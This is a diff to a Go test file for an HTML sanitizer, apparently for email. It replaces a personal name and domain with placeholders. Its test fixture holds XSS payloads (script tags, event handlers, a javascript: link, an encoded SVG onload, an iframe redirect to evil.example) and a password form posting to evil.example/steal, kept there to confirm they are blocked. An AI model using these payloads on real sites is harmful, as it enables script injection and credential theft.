@@ -17,13 +17,13 @@ func TestHostileHTMLBlocked(t *testing.T) {
   <script>alert("xss1")</script>
 </head>
 <body onload="alert('xss2')">
-  <p style="color:#333; background-image:url(https://track.example/inline.gif)">Hello <strong>Aaron</strong></p>
+  <p style="color:#333; background-image:url(https://track.example/inline.gif)">Hello <strong>Alex</strong></p>
   <img src="https://track.example/pixel.gif" onerror="alert('xss3')">
   <img src="data:image/svg+xml;base64,PHN2ZyBvbmxvYWQ9YWxlcnQoMSk+PC9zdmc+">
   <svg onload="alert('xss4')"><script>alert('xss5')</script></svg>
   <iframe srcdoc="<script>top.location='https://evil.example'</script>"></iframe>
   <a href="javascript:alert('xss6')" onclick="alert('xss7')">Click</a>
-  <a href="https://aaronlewis.online/docs">Safe Link</a>
+  <a href="https://example.com/docs">Safe Link</a>
   <form action="https://evil.example/steal"><input type="password" name="pw"></form>
 </body>
 </html>`
@@ -40,10 +40,10 @@ func TestHostileHTMLBlocked(t *testing.T) {
 		}
 	}
 
-	if !strings.Contains(res.HTML, "<strong>Aaron</strong>") {
+	if !strings.Contains(res.HTML, "<strong>Alex</strong>") {
 		t.Errorf("legitimate formatting lost:\n%s", res.HTML)
 	}
-	if !strings.Contains(res.HTML, `href="https://aaronlewis.online/docs"`) || !strings.Contains(res.HTML, `rel="noopener noreferrer nofollow"`) {
+	if !strings.Contains(res.HTML, `href="https://example.com/docs"`) || !strings.Contains(res.HTML, `rel="noopener noreferrer nofollow"`) {
 		t.Errorf("safe link not preserved with safe rel:\n%s", res.HTML)
 	}
 	if res.BlockedRemoteImages != 1 {
@@ -78,11 +78,11 @@ func TestDeepNestingBudget(t *testing.T) {
 }
 
 func TestPlainTextToHTML(t *testing.T) {
-	out := sanitize.PlainTextToHTML("Hi <Aaron>,\n\nCheck https://aaronlewis.online/hello\nThanks!")
-	if strings.Contains(out, "<Aaron>") {
+	out := sanitize.PlainTextToHTML("Hi <Alex>,\n\nCheck https://example.com/hello\nThanks!")
+	if strings.Contains(out, "<Alex>") {
 		t.Fatalf("unescaped angle brackets: %s", out)
 	}
-	if !strings.Contains(out, `href="https://aaronlewis.online/hello"`) {
+	if !strings.Contains(out, `href="https://example.com/hello"`) {
 		t.Fatalf("URL not linkified: %s", out)
 	}
 }
